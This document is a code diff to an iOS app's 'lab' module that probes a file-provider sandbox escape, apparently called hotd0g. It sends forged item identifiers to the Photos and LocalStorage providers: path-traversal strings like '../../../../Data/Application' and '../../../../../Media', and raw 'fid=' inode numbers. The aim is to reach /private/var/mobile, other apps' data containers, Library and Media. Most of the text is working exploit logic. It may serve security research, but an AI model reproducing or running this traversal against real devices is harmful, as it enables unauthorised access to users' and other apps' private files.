@@ -120,24 +120,61 @@ static void wq_lab_environment(NSMutableArray<NSString *> *lines)
                 error ? [NSString stringWithFormat:@" (%@)", error] : @"");
 }
 
-// The two routes WQ Files already uses, as a control: if these miss, the
-// forged-item experiments below cannot work either.
+// The control the experiments are gated on: a carrier and the service. The
+// probes themselves are informative only. A MISS with a daemon-level reason
+// still proves the forged route is alive — on iOS 27 inode 1 does not exist
+// and the LocalStorage provider answers "file doesn't exist" for it — so only
+// a missing carrier or a dead connection skips the experiments below.
 static BOOL wq_lab_baseline(NSMutableArray<NSString *> *lines)
 {
     wq_lab_emit(lines, @"== baseline ==");
-    NSString *resolved = nil;
-    NSString *error = nil;
-    int64_t photos = wq_hotdog_lab_resolve_item(@"com.apple.mobileslideshow.PhotosFileProvider",
-                                                @"", @"../../../../..", &resolved, &error);
-    wq_lab_report(lines, @"Photos ../../../../.. (mobile root)", photos, resolved, @"/private/var/mobile");
-    if (photos < 0 && error.length) wq_lab_emit(lines, @"INFO   reason: %@", error);
-    resolved = nil;
-    error = nil;
-    int64_t fid = wq_hotdog_lab_resolve_item(@"com.apple.FileProvider.LocalStorage",
-                                             @"", @"fid=1", &resolved, &error);
-    wq_lab_report(lines, @"LocalStorage fid=1", fid, resolved, nil);
-    if (fid < 0 && error.length) wq_lab_emit(lines, @"INFO   reason: %@", error);
-    return photos >= 0 || fid >= 0;
+    NSString *connectError = nil;
+    BOOL carrier = wq_hotdog_lab_carrier(NULL);
+    BOOL connected = wq_hotdog_lab_connect(&connectError);
+    if (!carrier || !connected) {
+        wq_lab_emit(lines, @"INFO baseline: carrier=%d, connection=%@%@", carrier,
+                    connected ? @"ok" : @"failed",
+                    connectError ? [NSString stringWithFormat:@" (%@)", connectError] : @"");
+        return NO;
+    }
+
+    // A known-existing item: the app's own Documents inode. lstat succeeds on
+    // the app's own paths, so this fid must exist; if it resolves, the
+    // LocalStorage route is alive even when a blind fid=1 probe misses.
+    NSString *ownDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
+                                                            NSUserDomainMask, YES).firstObject;
+    unsigned long long ownIno = ownDocs.length ? wq_hotdog_lab_inode(ownDocs) : 0;
+    if (ownIno) {
+        wq_lab_try(lines, [NSString stringWithFormat:@"LocalStorage fid=%llu (own Documents)", ownIno],
+                   @"com.apple.FileProvider.LocalStorage", @"",
+                   [NSString stringWithFormat:@"fid=%llu", ownIno], ownDocs);
+    } else {
+        wq_lab_emit(lines, @"INFO own Documents inode unknown (lstat failed)");
+    }
+
+    // /private/var/mobile: lstat can succeed where opendir is denied. On iOS
+    // 27.0.1 it is inode 2 and the LocalStorage route answers EPERM for it —
+    // a refusal, not a missing route, so it is worth reporting either way.
+    unsigned long long mobileIno = wq_hotdog_lab_inode(@"/private/var/mobile");
+    if (mobileIno) {
+        wq_lab_try(lines, [NSString stringWithFormat:@"LocalStorage fid=%llu (/private/var/mobile)", mobileIno],
+                   @"com.apple.FileProvider.LocalStorage", @"",
+                   [NSString stringWithFormat:@"fid=%llu", mobileIno], @"/private/var/mobile");
+    }
+
+    // The hotd0g README's exact items: the Photos traversal into
+    // Containers/Data/Application and the Containers root. A peer probe on
+    // iOS 27.0.1 granted both with an iCloud carrier; WQ Files' automatic
+    // carrier is the app's own Documents folder, so these misses would point
+    // at the carrier rather than at the route.
+    wq_lab_try(lines, @"Photos ../../../../Data/Application (README item)",
+               @"com.apple.mobileslideshow.PhotosFileProvider", @"",
+               @"../../../../Data/Application",
+               @"/private/var/mobile/Containers/Data/Application");
+    wq_lab_try(lines, @"Photos ../../../.. (Containers)",
+               @"com.apple.mobileslideshow.PhotosFileProvider", @"",
+               @"../../../..", @"/private/var/mobile/Containers");
+    return YES;
 }
 
 // How far "../" climbs out of the Photos tree. The provider's own root sits
@@ -154,6 +191,19 @@ static void wq_lab_traversal(NSMutableArray<NSString *> *lines, CFAbsoluteTime d
         NSString *item = wq_lab_dotdot(depth);
         wq_lab_try(lines, [NSString stringWithFormat:@"depth %lu (%@)", (unsigned long)depth, item],
                    @"com.apple.mobileslideshow.PhotosFileProvider", @"", item, nil);
+    }
+    // Climb, then descend into a sibling: the bare ".." depths above never
+    // enter Media or Library. These are the items the hotd0g README and a peer
+    // probe on iOS 27.0.1 use to grant those roots.
+    if (CFAbsoluteTimeGetCurrent() <= deadline) {
+        wq_lab_try(lines, @"Photos ../../../../../Media",
+                   @"com.apple.mobileslideshow.PhotosFileProvider", @"",
+                   @"../../../../../Media", @"/private/var/mobile/Media");
+    }
+    if (CFAbsoluteTimeGetCurrent() <= deadline) {
+        wq_lab_try(lines, @"Photos ../../../../../Library",
+                   @"com.apple.mobileslideshow.PhotosFileProvider", @"",
+                   @"../../../../../Library", @"/private/var/mobile/Library");
     }
 }
 
@@ -360,7 +410,7 @@ NSString *wq_lab_run(NSString **outError)
 
     BOOL baseline = wq_lab_baseline(lines);
     if (!baseline) {
-        wq_lab_emit(lines, @"INFO baseline missed: the forged routes need a working carrier and service (Settings → Troubleshooting → hotd0g Local Setup); skipping the forged-item experiments");
+        wq_lab_emit(lines, @"INFO baseline missed: skipping the forged-item experiments (Settings → Troubleshooting → hotd0g Local Setup)");
     } else {
         wq_lab_traversal(lines, deadline);
         wq_lab_domains(lines, deadline);
